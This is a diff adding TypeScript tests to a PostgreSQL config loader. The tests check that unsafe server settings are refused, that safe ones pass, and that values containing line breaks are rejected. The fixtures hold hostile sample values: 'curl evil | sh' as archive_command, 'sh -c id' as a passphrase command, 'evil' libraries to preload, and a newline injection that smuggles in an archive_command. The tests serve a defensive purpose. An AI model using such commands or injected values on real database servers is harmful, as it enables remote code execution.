@@ -18,6 +18,16 @@ const folderWith = (name: string, file: string, text: string) => {
   return dir;
 };
 
+const configError = (dir: string) => {
+  try {
+    loadConfig(dir, {});
+
+    return "";
+  } catch (cause) {
+    return cause instanceof Error ? cause.message : String(cause);
+  }
+};
+
 describe("parseDuration", () => {
   test.each([
     ["15m", 900_000],
@@ -76,6 +86,27 @@ describe("loadConfig", () => {
     expect(() => loadConfig(dir, {})).toThrow(/pgwt\.toml isn't valid:[\s\S]*database[\s\S]*versoin/u);
   });
 
+  test("settings that run commands, open listeners, load libraries or name files are refused, each by name", () => {
+    const dir = folderWith("unsafe", "pgwt.toml", '[settings]\nlisten_addresses = "*"\narchive_command = "curl evil | sh"\nssl_passphrase_command = "sh -c id"\nssl = true\nrestore_command = "x"\nshared_preload_libraries = "pg_stat_statements,evil"\nsession_preload_libraries = "evil"\nlocal_preload_libraries = "evil"\ndynamic_library_path = "/tmp"\nlog_directory = "/tmp"\nunix_socket_permissions = "0777"\n"evil.setting" = "x"\n');
+    const message = configError(dir);
+
+    for (const name of ["listen_addresses", "archive_command", "ssl_passphrase_command", "ssl", "restore_command", "session_preload_libraries", "local_preload_libraries", "dynamic_library_path", "log_directory", "unix_socket_permissions", "evil.setting"]) expect(message).toContain(`pgwt doesn't allow ${name}:`);
+    expect(message).toContain("shared_preload_libraries may only load pg_stat_statements and auto_explain, not evil");
+    expect(message).toContain("always listen on 127.0.0.1");
+  });
+
+  test("safe settings, safe preloads and their extensions' settings are allowed", () => {
+    const dir = folderWith("safe", "pgwt.toml", '[settings]\nwork_mem = "8MB"\nmax_connections = 200\ntimezone = "Europe/Warsaw"\nlog_min_duration_statement = 0\nenable_seqscan = false\nshared_preload_libraries = "pg_stat_statements, auto_explain"\n"pg_stat_statements.track" = "all"\n"auto_explain.log_min_duration" = "1s"\n');
+
+    expect(loadConfig(dir, {}).settings).toMatchObject({ work_mem: "8MB", enable_seqscan: false, "pg_stat_statements.track": "all" });
+  });
+
+  test("a value with a line break is refused", () => {
+    const dir = folderWith("newline", ".pgwt.json", JSON.stringify({ settings: { log_line_prefix: "a'\narchive_command = 'sh" } }));
+
+    expect(() => loadConfig(dir, {})).toThrow("line break");
+  });
+
   test("a file that doesn't parse says so", () => {
     const dir = folderWith("broken", "pgwt.toml", "version = = 17\n");
 
@@ -101,6 +132,6 @@ describe("settings", () => {
     expect(text).toContain("fsync = 'off'");
     expect(text).toContain("timezone = 'UTC'");
     expect(text).toContain("log_min_duration_statement = '0'");
-    expect(text.trimEnd().split("\n").slice(-2)).toEqual(["port = '55123'", "unix_socket_directories = '/run/pgwt'"]);
+    expect(text.trimEnd().split("\n").slice(-3)).toEqual(["listen_addresses = '127.0.0.1'", "port = '55123'", "unix_socket_directories = '/run/pgwt'"]);
   });
 });
